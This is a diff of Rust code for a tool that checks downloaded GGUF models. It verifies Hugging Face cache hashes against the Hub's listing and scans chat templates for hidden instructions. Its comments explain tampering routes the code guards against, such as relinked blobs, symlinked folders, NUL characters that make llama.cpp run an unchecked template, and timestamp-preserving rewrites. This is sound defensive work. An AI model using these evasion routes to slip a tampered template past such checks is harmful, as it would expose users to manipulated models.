@@ -12,7 +12,8 @@
 //!   template with the original is a later step. A template identical to its original
 //!   needs no scan (vendors' own templates do say things like "do not tell the user about
 //!   function calls"); one with no original to compare with is Blocked when the scan finds
-//!   anything.
+//!   anything. The SHA-256 of the template the check read goes into the result
+//!   ([`Report::checked_template`]), and the engine verifies it at load.
 //! - **Re-hash** ([`rehash_hf_blob`]): a file in the Hugging Face cache is a link to a blob
 //!   named after its SHA-256. A blob whose content doesn't match its name is **Blocked**.
 //!
@@ -26,7 +27,7 @@ use std::io::{Read, Seek, SeekFrom};
 use std::path::{Path, PathBuf};
 
 /// The rules' version. A stored result from older rules is checked again.
-pub const RULES: u32 = 2;
+pub const RULES: u32 = 8;
 
 /// The largest `general.alignment` accepted (llama.cpp writes 32).
 pub const MAX_ALIGNMENT: u64 = 64 << 10;
@@ -113,6 +114,13 @@ pub struct Report {
     /// when this copy's differs from it ([`original_path`]).
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub template: Option<String>,
+    /// SHA-256 of the model's own chat template (the GGUF's, else the stored one next to it)
+    /// as the check read it, when that template is the one to be used. The engine hashes
+    /// what it reads at load and refuses on a mismatch (#616): the files could have changed
+    /// between the check and the load. `None` when the original is used instead
+    /// ([`Report::template`]) or the model has no template.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub checked_template: Option<String>,
 }
 
 impl Report {
@@ -127,11 +135,17 @@ impl Report {
             findings,
             rules: RULES,
             template: None,
+            checked_template: None,
         }
     }
 
     fn with_template(mut self, sha256: Option<String>) -> Self {
         self.template = sha256;
+        self
+    }
+
+    fn with_checked_template(mut self, sha256: Option<String>) -> Self {
+        self.checked_template = sha256;
         self
     }
 }
@@ -722,7 +736,8 @@ fn longest_run(s: &str, is: impl Fn(char) -> bool) -> (usize, usize) {
     (best, at)
 }
 
-/// A short excerpt around byte `at`, with invisible characters spelled out.
+/// A short excerpt around byte `at`, with invisible and control characters spelled out, so
+/// a template can't send terminal escapes to the person reading the message.
 fn excerpt(s: &str, at: usize, len: usize) -> String {
     let mut start = at.saturating_sub(20).min(s.len());
     while !s.is_char_boundary(start) {
@@ -735,7 +750,7 @@ fn excerpt(s: &str, at: usize, len: usize) -> String {
     s[start..end]
         .chars()
         .map(|c| {
-            if invisible(c) {
+            if invisible(c) || (c.is_control() && c != '\n') {
                 format!("<U+{:04X}>", c as u32)
             } else {
                 c.to_string()
@@ -879,6 +894,68 @@ pub fn sha256_file(path: &Path, mut progress: impl FnMut(u64)) -> std::io::Resul
     Ok(h.finalize().iter().map(|b| format!("{b:02x}")).collect())
 }
 
+/// A re-hash result, also compared with the hash the Hub lists for the file when that's
+/// known. Matching the listing verifies a plain copy; not matching it is Blocked, even for a
+/// blob whose name matches its content (someone can add a matching blob and relink).
+fn against_hub(r: &Rehash, listed: Option<&Listed>, part: &Path) -> Vec<Finding> {
+    let actual = match r {
+        Rehash::Matches { sha256 } | Rehash::NoName { sha256 } => Some(sha256),
+        Rehash::Mismatch { actual, .. } => Some(actual),
+        Rehash::Outside { .. } => None,
+    };
+    let want = match listed {
+        Some(Listed::Sha256(s)) => Some(s),
+        Some(Listed::Missing) => {
+            let mut out = Vec::from_iter(r.finding());
+            out.push(Finding::blocked(
+                "rehash.hub_unlisted",
+                "Hugging Face doesn't list this file for this revision.",
+                part.display().to_string(),
+            ));
+            return out;
+        }
+        Some(Listed::NotSnapshot) => {
+            let mut out = Vec::from_iter(r.finding());
+            out.push(Finding::blocked(
+                "rehash.not_snapshot",
+                "The file isn't in a Hugging Face cache snapshot, so it can't be compared with Hugging Face's list.",
+                part.display().to_string(),
+            ));
+            return out;
+        }
+        Some(Listed::Unavailable(e)) => {
+            let mut out = Vec::from_iter(r.finding());
+            out.push(Finding::new(
+                "rehash.hub_unavailable",
+                Severity::Info,
+                "The file couldn't be compared with Hugging Face's list this time; it will be on the next check.",
+                format!("{}: {}", part.display(), printable(e)),
+            ));
+            return out;
+        }
+        None => None,
+    };
+    Vec::from_iter(against_listed(r, want, actual, part))
+}
+
+fn against_listed(
+    r: &Rehash,
+    listed: Option<&String>,
+    actual: Option<&String>,
+    part: &Path,
+) -> Option<Finding> {
+    match (listed, actual) {
+        (Some(want), Some(got)) if want != got => Some(Finding::blocked(
+            "rehash.hub_mismatch",
+            "The file isn't the one Hugging Face lists for this revision.",
+            format!("{}: listed SHA-256 {want}, found {got}", part.display()),
+        )),
+        // It's the listed file: a plain copy is verified.
+        (Some(_), Some(_)) if matches!(r, Rehash::NoName { .. }) => None,
+        _ => r.finding(),
+    }
+}
+
 /// What re-hashing a file in the Hugging Face cache found.
 #[derive(Clone, Debug, PartialEq, Eq)]
 pub enum Rehash {
@@ -930,6 +1007,8 @@ pub fn rehash_hf_blob(
     progress: impl FnMut(u64),
 ) -> std::io::Result<Rehash> {
     let target = std::fs::canonicalize(path)?;
+    // Taken before the cache is resolved: the path is written against the cache as given.
+    let rel = cache_rel(path, cache);
     let cache = std::fs::canonicalize(cache)?;
     let in_blobs = target.parent().is_some_and(|d| {
         d.file_name().is_some_and(|n| n == "blobs")
@@ -940,8 +1019,17 @@ pub fn rehash_hf_blob(
                         .is_some_and(|n| n.starts_with("models--"))
             })
     });
+    // A file under a repo of the cache links only into that repo's own blobs.
+    let same_repo = match rel.as_deref() {
+        Some([repo, ..]) => target
+            .parent()
+            .and_then(Path::parent)
+            .and_then(Path::file_name)
+            .is_some_and(|n| n == repo.as_str()),
+        _ => true,
+    };
     let linked = std::fs::symlink_metadata(path)?.file_type().is_symlink();
-    if linked && !in_blobs {
+    if linked && !(in_blobs && same_repo) {
         return Ok(Rehash::Outside { target });
     }
     let expected = target
@@ -1021,18 +1109,52 @@ fn hf_cache_of_blob(path: &Path) -> Option<PathBuf> {
 }
 
 /// What identifies a file's content for the stored result: a changed file has a different
-/// size, modification time or (on Unix) inode, and is checked again.
+/// size, modification time, file (inode on Unix, volume and 128-bit file id on Windows) or
+/// change time, and is checked again (#471):
+/// - **A file replaced by renaming another over it** has another inode or file id.
+/// - **An in-place write that restores the modification time:**
+///   - on Unix it's still seen, since a program can't set the change time back;
+///   - on Windows it's seen unless the writer also sets `ChangeTime` back, which needs
+///     only the right to write the file's attributes;
+///   - on FAT and exFAT there's no change time, so it isn't seen.
+///
+///   Someone with that much access to the models folder can also edit the stored results.
 #[derive(Clone, Debug, PartialEq, Eq, Hash, Serialize, Deserialize)]
 pub struct FileId {
     pub path: PathBuf,
     pub size: u64,
     pub modified_ns: u128,
+    /// The device on Unix; the volume serial number on Windows.
     pub dev: u64,
+    /// The inode on Unix; 0 on Windows (see `file_id`).
     pub ino: u64,
+    /// The file's 128-bit id on its volume, on Windows; 0 elsewhere.
+    #[serde(default)]
+    pub file_id: u128,
+    /// The change time in nanoseconds (Unix `ctime`; Windows `ChangeTime`, since 1601).
+    #[serde(default)]
+    pub changed_ns: i128,
 }
 
 impl FileId {
     pub fn of(path: &Path) -> std::io::Result<Self> {
+        // On Windows, everything comes from one handle, so a file swapped between two reads
+        // can't give a mixed identity. It's opened for its attributes only, sharing
+        // everything, so a file someone else holds open is still read, never taken as gone.
+        #[cfg(windows)]
+        let file = {
+            use std::os::windows::fs::OpenOptionsExt;
+            use windows_sys::Win32::Storage::FileSystem::{
+                FILE_READ_ATTRIBUTES, FILE_SHARE_DELETE, FILE_SHARE_READ, FILE_SHARE_WRITE,
+            };
+            std::fs::OpenOptions::new()
+                .access_mode(FILE_READ_ATTRIBUTES)
+                .share_mode(FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE)
+                .open(path)?
+        };
+        #[cfg(windows)]
+        let m = file.metadata()?;
+        #[cfg(not(windows))]
         let m = std::fs::metadata(path)?;
         let modified_ns = m
             .modified()?
@@ -1040,18 +1162,30 @@ impl FileId {
             .map(|d| d.as_nanos())
             .unwrap_or(0);
         #[cfg(unix)]
-        let (dev, ino) = {
+        let (dev, ino, file_id, changed_ns) = {
             use std::os::unix::fs::MetadataExt;
-            (m.dev(), m.ino())
+            (
+                m.dev(),
+                m.ino(),
+                0,
+                i128::from(m.ctime()) * 1_000_000_000 + i128::from(m.ctime_nsec()),
+            )
         };
-        #[cfg(not(unix))]
-        let (dev, ino) = (0, 0);
+        #[cfg(windows)]
+        let (dev, ino, file_id, changed_ns) = {
+            let w = crate::winfile::windows_file_identity(&file)?;
+            (w.volume, 0, w.file_id, i128::from(w.changed) * 100)
+        };
+        #[cfg(not(any(unix, windows)))]
+        let (dev, ino, file_id, changed_ns) = (0, 0, 0, 0);
         Ok(Self {
             path: path.to_path_buf(),
             size: m.len(),
             modified_ns,
             dev,
             ino,
+            file_id,
+            changed_ns,
         })
     }
 }
@@ -1065,7 +1199,19 @@ pub struct Origin {
     pub originals: Option<PathBuf>,
     /// The catalogue to compare with; `None`: the built-in one.
     pub catalog: Option<crate::Catalog>,
+    /// The official templates; `None`: the reviewed list compiled in.
+    pub official: Option<Vec<crate::official::OfficialTemplate>>,
+    /// Renders a template with a few plain chats (dn-inference's `render_probes`), so text it
+    /// only builds at render time is scanned too. `None`: the source alone is scanned.
+    pub render: Option<Render>,
+    /// The SHA-256 the Hub lists for each part at its snapshot's revision ([`hub_hashes`]).
+    /// A part whose content isn't that is Blocked; a plain copy that matches is verified.
+    pub hub_sha256: std::collections::HashMap<PathBuf, Listed>,
 }
+
+/// A template renderer for the scan: `(template, bos, eos)` → the prompt it builds for each
+/// of a few chats, as the runtime renders it (dn-inference's `render_probes`).
+pub type Render = fn(&str, &str, &str) -> Vec<Result<String, String>>;
 
 /// Where the original chat template with `sha256` is kept in `dir`.
 pub fn original_path(dir: &Path, sha256: &str) -> PathBuf {
@@ -1223,7 +1369,7 @@ fn reference_findings(
     origin: &Origin,
     catalog: &crate::Catalog,
     findings: &mut Vec<Finding>,
-) -> Option<String> {
+) -> (Option<String>, Option<String>) {
     let entry = catalogue_entry(first, catalog);
     if let (Some(e), Some(want)) = (entry, entry.and_then(|e| e.tokenizer_sha256.as_deref()))
         && g.layout.tokenizer_sha256.as_deref() != Some(want)
@@ -1236,16 +1382,27 @@ fn reference_findings(
     }
     let template = match effective_template(g, first) {
         Ok(Some(t)) => t,
-        Ok(None) => return None,
+        Ok(None) => return (None, None),
         Err(e) => {
             findings.push(Finding::blocked(
                 "structure.unreadable",
                 "The model's chat template can't be read.",
                 e.to_string(),
             ));
-            return None;
+            return (None, None);
         }
     };
+    // llama.cpp reads the template as a C string: from a NUL on, it sees nothing, and an
+    // empty template makes it fall back to the stored one, which this check didn't read.
+    // So what's checked wouldn't be what runs.
+    if let Some(at) = template.find('\0') {
+        findings.push(Finding::blocked(
+            "template.nul",
+            "The chat template contains a NUL character, so the template the model would run isn't the one checked.",
+            format!("at byte {at}"),
+        ));
+        return (None, None);
+    }
     let sha = sha256_hex(template.as_bytes());
     let known = |h: &str| {
         catalog
@@ -1253,16 +1410,39 @@ fn reference_findings(
             .iter()
             .any(|e| e.template_sha256.as_deref() == Some(h))
     };
+    let official = match &origin.official {
+        Some(list) => list.iter().find(|t| t.template_sha256 == sha),
+        None => crate::official::official(&sha),
+    };
+    if let Some(o) = official {
+        // A publisher's own template, reviewed: used as it is. What the scan finds in it is
+        // shown, as a note.
+        findings.push(Finding::new(
+            "template.official",
+            Severity::Info,
+            "Official template, reviewed.",
+            format!(
+                "{} at {} ({}); {}",
+                o.repo,
+                &o.revision[..12],
+                o.license,
+                o.reviewed
+            ),
+        ));
+        findings.extend(scan_template(&template).into_iter().map(|mut f| {
+            f.severity = Severity::Info;
+            f
+        }));
+        if entry.is_none() && g.layout.tokenizer_sha256.is_some() {
+            findings.push(tokenizer_unverified(&sha));
+        }
+        return (None, Some(sha));
+    }
     if known(&sha) {
         if entry.is_none() && g.layout.tokenizer_sha256.is_some() {
-            findings.push(Finding::new(
-                "tokenizer.unverified",
-                Severity::Info,
-                "The chat template is a known original's, but this model isn't one Almend knows, so its tokenizer isn't compared.",
-                format!("template {sha}"),
-            ));
+            findings.push(tokenizer_unverified(&sha));
         }
-        return None;
+        return (None, Some(sha));
     }
     if let Some(original) = entry.and_then(|e| e.template_sha256.clone()) {
         let have = origin
@@ -1277,7 +1457,7 @@ fn reference_findings(
                 "This copy's chat template differs from the original, so the original is used.",
                 format!("template {sha}, original {original}"),
             ));
-            return Some(original);
+            return (Some(original), None);
         }
         findings.push(Finding::warning(
             "template.original_unavailable",
@@ -1286,8 +1466,8 @@ fn reference_findings(
         ));
         // Its own template would be used if the Warning is accepted: anything the scan finds
         // in it is a stop, as for any template nothing verified.
-        findings.extend(blocked_scan(&template));
-        return None;
+        findings.extend(blocked_scan(&template, origin.render, g));
+        return (None, Some(sha));
     }
     findings.push(Finding::warning(
         "template.unverified",
@@ -1295,19 +1475,197 @@ fn reference_findings(
         format!("template {sha}"),
     ));
     // Unverified: anything the scan finds is a stop.
-    findings.extend(blocked_scan(&template));
-    None
+    findings.extend(blocked_scan(&template, origin.render, g));
+    (None, Some(sha))
 }
 
-/// The scan's findings for a template nothing verified, each a stop.
-fn blocked_scan(template: &str) -> Vec<Finding> {
-    scan_template(template)
-        .into_iter()
-        .map(|mut f| {
-            f.severity = Severity::Blocked;
-            f
-        })
+/// The note that only the template was verified: the model isn't one Almend knows, so its
+/// tokenizer isn't compared.
+fn tokenizer_unverified(template_sha: &str) -> Finding {
+    Finding::new(
+        "tokenizer.unverified",
+        Severity::Info,
+        "The chat template is a known original's, but this model isn't one Almend knows, so its tokenizer isn't compared.",
+        format!("template {template_sha}"),
+    )
+}
+
+/// The scan's findings for a template nothing verified, each a stop: in its source and,
+/// when a renderer is given, in the prompts it renders (where text built with `replace`,
+/// `join` and the like shows). A template that can't be rendered is a Warning: it would fail
+/// at chat time too.
+fn blocked_scan(template: &str, render: Option<Render>, g: &Gguf) -> Vec<Finding> {
+    let mut out = scan_template(template);
+    let mut failed = Vec::new();
+    if let Some(render) = render {
+        // Every plausible BOS/EOS text the runtime could pass: llama.cpp's own result, the
+        // token as written, and none. A template can branch on them.
+        let text = |s: &Option<crate::gguf::Special>| s.as_ref().map(|s| s.text.clone());
+        let raw = |s: &Option<crate::gguf::Special>| s.as_ref().map(|s| s.raw.clone());
+        let (bos, eos) = (&g.layout.bos, &g.layout.eos);
+        let mut variants = vec![
+            (text(bos).unwrap_or_default(), text(eos).unwrap_or_default()),
+            (raw(bos).unwrap_or_default(), raw(eos).unwrap_or_default()),
+            (String::new(), String::new()),
+        ];
+        variants.dedup();
+        // Every chat that renders is scanned, even when another one fails.
+        for (b, e) in &variants {
+            for r in render(template, b, e) {
+                match r {
+                    Ok(p) => {
+                        for mut f in scan_template(&p) {
+                            if !out.iter().any(|o| o.code == f.code) {
+                                f.reason = format!("In the prompt it builds: {}", f.reason);
+                                out.push(f);
+                            }
+                        }
+                    }
+                    Err(e) => failed.push(e),
+                }
+            }
+        }
+    }
+    for f in &mut out {
+        f.severity = Severity::Blocked;
+    }
+    if let Some(e) = failed.first() {
+        out.push(Finding::warning(
+            "template.render_failed",
+            "The chat template couldn't be rendered for one of the test chats.",
+            format!("{} of the test renders: {}", failed.len(), printable(e)),
+        ));
+    }
+    // Special tokens set up unlike a normal model's: a template can branch on their text, and
+    // what the runtime passes for them can differ from every variant rendered here. For a
+    // template nothing verified, that's a stop.
+    for (name, s) in [("BOS", &g.layout.bos), ("EOS", &g.layout.eos)] {
+        let odd = match s {
+            None => None,
+            Some(s) if s.key_out_of_range => Some("its id is outside the vocabulary"),
+            Some(s) if !s.from_key => Some("the file doesn't name it"),
+            Some(s) if !s.control => Some("it isn't a control token"),
+            Some(_) => None,
+        };
+        if let Some(why) = odd {
+            out.push(Finding::blocked(
+                "tokenizer.special_unusual",
+                "The model's start or end token is set up unusually.",
+                format!("{name}: {why}"),
+            ));
+        }
+    }
+    out
+}
+
+/// `s` with control characters removed, for text a template wrote (a `raise_exception`
+/// message) that ends up in a message or a log.
+fn printable(s: &str) -> String {
+    s.chars()
+        .filter(|c| !c.is_control() && !invisible(*c))
+        .take(500)
         .collect()
+}
+
+/// `file`'s path below the Hugging Face cache `cache`, taken from the path as written (the
+/// cache as configured or its canonical form), each component plain UTF-8. `None` if it
+/// isn't below the cache, or if the folder it's in resolves anywhere else: a directory
+/// symlink below the cache would otherwise lend the file another repo's identity.
+fn cache_rel(file: &Path, cache: &Path) -> Option<Vec<String>> {
+    let canon_cache = std::fs::canonicalize(cache).ok()?;
+    let abs = std::path::absolute(file).ok()?;
+    let given = std::path::absolute(cache).ok()?;
+    let rel = abs
+        .strip_prefix(&given)
+        .or_else(|_| abs.strip_prefix(&canon_cache))
+        .ok()?;
+    let comps: Vec<String> = rel
+        .components()
+        .map(|c| match c {
+            std::path::Component::Normal(s) => s.to_str().map(str::to_string),
+            _ => None,
+        })
+        .collect::<Option<_>>()?;
+    let parent = rel.parent()?;
+    (std::fs::canonicalize(abs.parent()?).ok()? == canon_cache.join(parent)).then_some(comps)
+}
+
+/// `(org/name, revision, path in the snapshot)` for a file in the Hugging Face cache
+/// `cache`: the path below the cache must be exactly `models--org--name/snapshots/<40 hex>/
+/// <path>` as written ([`cache_rel`]), with no `models--…` folder nested inside, so neither
+/// a nested folder nor a directory symlink can pass as another repo.
+fn hf_snapshot_of(file: &Path, cache: &Path) -> Option<(String, String, String)> {
+    let comps = cache_rel(file, cache)?;
+    let [repo, snapshots, rev, rest @ ..] = comps.as_slice() else {
+        return None;
+    };
+    let (org, name) = repo.strip_prefix("models--")?.split_once("--")?;
+    if snapshots != "snapshots" || rest.is_empty() || rest.iter().any(|c| c.starts_with("models--"))
+    {
+        return None;
+    }
+    if rev.len() != 40 || !rev.chars().all(|c| c.is_ascii_hexdigit()) {
+        return None;
+    }
+    Some((format!("{org}/{name}"), rev.to_string(), rest.join("/")))
+}
+
+/// What the Hub's listing says about one part of a model in a Hugging Face cache snapshot.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub enum Listed {
+    /// The SHA-256 the Hub lists for it at the snapshot's revision.
+    Sha256(String),
+    /// The listing was read and doesn't have this file, or the Hub doesn't know the
+    /// revision: it isn't a file Hugging Face published there.
+    Missing,
+    /// The listing couldn't be read (offline, a gated repo, an error), or lists the file
+    /// without a SHA-256: nothing to compare with this time.
+    Unavailable(String),
+    /// The file is in the cache but not at a snapshot path the Hub's listing can name (a
+    /// blob given directly, a nested or linked folder): it can't be compared, so it's
+    /// Blocked.
+    NotSnapshot,
+}
+
+/// What the Hub lists for each part of the model at `first`, when it's in a Hugging Face
+/// cache snapshot: one listing request per revision, no file download. Every part gets an
+/// answer; one that isn't at a snapshot path is [`Listed::NotSnapshot`].
+pub async fn hub_hashes(
+    first: &Path,
+    cache: &Path,
+    hub: &crate::hub::HubClient,
+) -> std::collections::HashMap<PathBuf, Listed> {
+    use crate::hub::HubError;
+    let mut out = std::collections::HashMap::new();
+    let parts = model_files(first).unwrap_or_else(|_| vec![first.to_path_buf()]);
+    let mut listings: std::collections::HashMap<
+        (String, String),
+        Result<Vec<crate::hub::RepoFile>, HubError>,
+    > = std::collections::HashMap::new();
+    for p in parts {
+        let Some((repo, rev, path)) = hf_snapshot_of(&p, cache) else {
+            out.insert(p, Listed::NotSnapshot);
+            continue;
+        };
+        let key = (repo, rev);
+        if !listings.contains_key(&key) {
+            let files = hub.files(&key.0, &key.1).await;
+            listings.insert(key.clone(), files);
+        }
+        let listed = match &listings[&key] {
+            Ok(files) => match files.iter().find(|f| f.path == path) {
+                None => Listed::Missing,
+                Some(f) => match &f.sha256 {
+                    Some(sha) => Listed::Sha256(sha.to_ascii_lowercase()),
+                    None => Listed::Unavailable("the Hub lists no SHA-256 for it".into()),
+                },
+            },
+            Err(HubError::NotFound(_)) => Listed::Missing,
+            Err(e) => Listed::Unavailable(e.to_string()),
+        };
+        out.insert(p, listed);
+    }
+    out
 }
 
 /// Runs every check on the model at `first` (all its parts, the embedded chat template and
@@ -1338,13 +1696,19 @@ pub fn check_model(first: &Path, origin: &Origin, mut progress: impl FnMut(u64))
         let cache = hf_cache_of_blob(p).or_else(|| origin.hf_cache.clone());
         if let Some(cache) = cache {
             match rehash_hf_blob(p, &cache, |n| progress(done + n)) {
-                Ok(r) => findings.extend(r.finding()),
+                Ok(r) => {
+                    // Once the Hub was asked, a part it gave no answer for isn't verified.
+                    let listed = origin.hub_sha256.get(p).or_else(|| {
+                        (!origin.hub_sha256.is_empty()).then_some(&Listed::NotSnapshot)
+                    });
+                    findings.extend(against_hub(&r, listed, p))
+                }
                 Err(e) => findings.push(unreadable(p, e)),
             }
         }
         done += std::fs::metadata(p).map(|m| m.len()).unwrap_or(0);
     }
-    let template = match Gguf::open(first) {
+    let (template, checked_template) = match Gguf::open(first) {
         Ok(g) => {
             let builtin;
             let catalog = match &origin.catalog {
@@ -1356,9 +1720,11 @@ pub fn check_model(first: &Path, origin: &Origin, mut progress: impl FnMut(u64))
             };
             reference_findings(&g, first, origin, catalog, &mut findings)
         }
-        Err(_) => None, // already Blocked by the structure check
+        Err(_) => (None, None), // already Blocked by the structure check
     };
-    Report::new(findings).with_template(template)
+    Report::new(findings)
+        .with_template(template)
+        .with_checked_template(checked_template)
 }
 
 // ---------------------------------------------------------------------------------------
@@ -1371,10 +1737,22 @@ pub fn check_model(first: &Path, origin: &Origin, mut progress: impl FnMut(u64))
 pub struct CheckKey {
     pub files: Vec<FileId>,
     pub sidecar: Option<FileId>,
+    /// The SHA-256 of the stored template's content. A rewrite within one timestamp tick
+    /// moves no stamp in [`FileId`], so a same-size template written right after an accepted
+    /// one would reuse its result (#612). The model's files aren't hashed for the key: they're
+    /// gigabytes, and a download replaces them by renaming, which changes their file id.
+    /// `None` without a stored template, or when it's larger than a template can be (it's
+    /// then not used).
+    #[serde(default)]
+    pub sidecar_sha256: Option<String>,
     /// The Hugging Face cache the check knew of: a result from a run that saw another cache
     /// isn't reused.
     #[serde(default)]
     pub hf_cache: Option<PathBuf>,
+    /// The Hub's listing was compared: a result from a check without it (offline) is
+    /// checked again once it can be read ([`CheckCache::needs_hub`]).
+    #[serde(default)]
+    pub hub_listed: bool,
     pub rules: u32,
 }
 
@@ -1386,13 +1764,45 @@ impl CheckKey {
             .map(|p| FileId::of(p))
             .collect::<std::io::Result<_>>()?;
         let side = crate::template::sidecar_path(first);
+        // Only a sidecar that isn't there is "none". One that can't be read (locked, no
+        // permission) is an error, so it's never mistaken for an absent template.
+        let sidecar = match FileId::of(&side) {
+            Ok(id) => Some(id),
+            Err(e) if e.kind() == std::io::ErrorKind::NotFound => None,
+            Err(e) => return Err(e),
+        };
+        let sidecar_sha256 = match &sidecar {
+            Some(id) if id.size <= crate::template::MAX_TEMPLATE_BYTES as u64 => {
+                sidecar_hash(&side)?
+            }
+            _ => None,
+        };
         Ok(Self {
             files,
-            sidecar: FileId::of(&side).ok(),
+            sidecar,
+            sidecar_sha256,
             hf_cache: origin.hf_cache.clone(),
+            // Compared with the Hub only when every part got an answer from it.
+            hub_listed: !origin.hub_sha256.is_empty()
+                && origin
+                    .hub_sha256
+                    .values()
+                    .all(|l| !matches!(l, Listed::Unavailable(_))),
             rules: RULES,
         })
     }
+}
+
+/// The SHA-256 of the template at `side`, read up to [`crate::template::MAX_TEMPLATE_BYTES`];
+/// `None` when it's longer (then it's not used as a template).
+fn sidecar_hash(side: &Path) -> std::io::Result<Option<String>> {
+    use std::io::Read;
+    let max = crate::template::MAX_TEMPLATE_BYTES;
+    let mut b = Vec::new();
+    std::fs::File::open(side)?
+        .take(max as u64 + 1)
+        .read_to_end(&mut b)?;
+    Ok((b.len() <= max).then(|| sha256_hex(&b)))
 }
 
 /// Results of earlier checks, in a JSON file the app chooses (`None`: kept in memory only).
@@ -1431,6 +1841,21 @@ impl CheckCache {
             .take()
     }
 
+    /// Whether a result for `first` as it is now is stored (so nothing needs fetching).
+    pub fn has(&self, first: &Path, origin: &Origin) -> bool {
+        CheckKey::of(first, origin).is_ok_and(|k| self.get(&k).is_some())
+    }
+
+    /// Whether the Hub's listing should be read for `first`: there's no stored result that
+    /// was compared with it.
+    pub fn needs_hub(&self, first: &Path, origin: &Origin) -> bool {
+        let Ok(mut k) = CheckKey::of(first, origin) else {
+            return true;
+        };
+        k.hub_listed = true;
+        self.get(&k).is_none()
+    }
+
     /// The stored result for `key`. Its state is worked out again from its findings, and a
     /// result from other rules isn't used.
     fn get(&self, key: &CheckKey) -> Option<Report> {
@@ -1438,7 +1863,12 @@ impl CheckCache {
         e.iter()
             .find(|(k, r)| k == key && r.rules == RULES)
             .filter(|(_, r)| r.template.as_deref().is_none_or(is_sha256))
-            .map(|(_, r)| Report::new(r.findings.clone()).with_template(r.template.clone()))
+            .filter(|(_, r)| r.checked_template.as_deref().is_none_or(is_sha256))
+            .map(|(_, r)| {
+                Report::new(r.findings.clone())
+                    .with_template(r.template.clone())
+                    .with_checked_template(r.checked_template.clone())
+            })
     }
 
     fn put(&self, key: CheckKey, report: Report) {
@@ -1453,22 +1883,138 @@ impl CheckCache {
         }
         if let Some(p) = &self.path
             && let Ok(data) = serde_json::to_vec(&*e)
+            && let Err(err) = save_file(p, &data)
         {
-            let mut tmp = p.as_os_str().to_owned();
-            tmp.push(".tmp");
-            // The models folder may not exist yet, as on a first run of a model outside it.
-            let dir = p.parent().filter(|d| !d.as_os_str().is_empty());
-            let saved = dir
-                .map_or(Ok(()), std::fs::create_dir_all)
-                .and_then(|()| std::fs::write(&tmp, data))
-                .and_then(|()| std::fs::rename(&tmp, p));
-            if let Err(err) = saved {
-                *self.save_error.lock().unwrap_or_else(|p| p.into_inner()) = Some(format!(
-                    "couldn't save model check results to {}: {err}",
-                    p.display()
-                ));
-            }
+            *self.save_error.lock().unwrap_or_else(|p| p.into_inner()) = Some(format!(
+                "couldn't save model check results to {}: {err}",
+                p.display()
+            ));
         }
+    }
+}
+
+/// Writes `data` to `path` through a temporary file, creating the folder first: the models
+/// folder may not exist yet, as on a first run of a model outside it.
+fn save_file(path: &Path, data: &[u8]) -> std::io::Result<()> {
+    let mut tmp = path.as_os_str().to_owned();
+    tmp.push(format!(".{}.tmp", std::process::id()));
+    let dir = path.parent().filter(|d| !d.as_os_str().is_empty());
+    dir.map_or(Ok(()), std::fs::create_dir_all)
+        .and_then(|()| std::fs::write(&tmp, data))
+        .and_then(|()| std::fs::rename(&tmp, path))
+}
+
+/// The Warnings that mean the model's own chat template, which nothing verified, would be
+/// used. `--accept-model-warnings` doesn't cover them: only accepting that exact template
+/// does ([`gate`]'s `templates`, `dn --accept-template`).
+pub const UNVERIFIED_TEMPLATE: [&str; 2] = ["template.unverified", "template.original_unavailable"];
+
+fn is_unverified_template(f: &Finding) -> bool {
+    f.severity == Severity::Warning && UNVERIFIED_TEMPLATE.contains(&f.code.as_str())
+}
+
+/// The SHA-256 of the unverified chat template that would be used, when the report has one
+/// of the [`UNVERIFIED_TEMPLATE`] Warnings.
+pub fn unverified_template(r: &Report) -> Option<&str> {
+    r.findings
+        .iter()
+        .filter(|f| is_unverified_template(f))
+        .find_map(|f| template_of_detail(&f.detail))
+}
+
+/// The template hash in an [`UNVERIFIED_TEMPLATE`] finding's detail, which starts with
+/// `template <sha256>`.
+fn template_of_detail(detail: &str) -> Option<&str> {
+    let rest = detail.strip_prefix("template ")?;
+    let sha = rest.get(..64)?;
+    let end = rest[64..].chars().next();
+    (is_sha256(sha) && end.is_none_or(|c| c == ',')).then_some(sha)
+}
+
+/// Unverified chat templates the person accepted, each for one model's files (`dn
+/// --accept-template`), in a JSON file in the models folder (`None`: in memory only).
+/// A changed file, or another template, isn't covered: the model is refused again.
+pub struct TemplateAcceptances {
+    path: Option<PathBuf>,
+    entries: std::sync::Mutex<Vec<AcceptedTemplate>>,
+    /// Why the file couldn't be read. Nothing in it counts then, and it isn't overwritten.
+    broken: Option<String>,
+}
+
+#[derive(Clone, Debug, PartialEq, Eq, Serialize, Deserialize)]
+struct AcceptedTemplate {
+    /// Every file of the model, as [`CheckKey::files`].
+    files: Vec<FileId>,
+    template_sha256: String,
+}
+
+impl TemplateAcceptances {
+    /// Most acceptances kept; the oldest go first.
+    const MAX: usize = 256;
+
+    pub fn open(path: Option<PathBuf>) -> Self {
+        let read = match &path {
+            None => Ok(vec![]),
+            Some(p) => match std::fs::read(p) {
+                Ok(b) => serde_json::from_slice(&b).map_err(|e| format!("{}: {e}", p.display())),
+                Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(vec![]),
+                Err(e) => Err(format!("{}: {e}", p.display())),
+            },
+        };
+        let (entries, broken) = match read {
+            Ok(e) => (e, None),
+            Err(e) => (vec![], Some(e)),
+        };
+        Self {
+            path,
+            entries: std::sync::Mutex::new(entries),
+            broken,
+        }
+    }
+
+    /// Why the accepted templates couldn't be read, if they couldn't: none of them counts,
+    /// and none can be added until the file is fixed or deleted.
+    pub fn load_error(&self) -> Option<&str> {
+        self.broken.as_deref()
+    }
+
+    /// The template accepted for exactly these files, if any.
+    pub fn accepted(&self, files: &[FileId]) -> Option<String> {
+        let e = self.entries.lock().unwrap_or_else(|p| p.into_inner());
+        e.iter()
+            .find(|a| a.files == files && is_sha256(&a.template_sha256))
+            .map(|a| a.template_sha256.clone())
+    }
+
+    /// Remembers that `template_sha256` is accepted for these files, in place of anything
+    /// accepted for the same model before. An error means it holds for this run only.
+    pub fn accept(&self, files: &[FileId], template_sha256: &str) -> Result<(), String> {
+        if let Some(b) = &self.broken {
+            return Err(format!(
+                "the accepted template isn't remembered: the accepted templates couldn't be read ({b})"
+            ));
+        }
+        let mut e = self.entries.lock().unwrap_or_else(|p| p.into_inner());
+        let first = files.first().map(|f| &f.path);
+        e.retain(|a| a.files.first().map(|f| &f.path) != first);
+        e.push(AcceptedTemplate {
+            files: files.to_vec(),
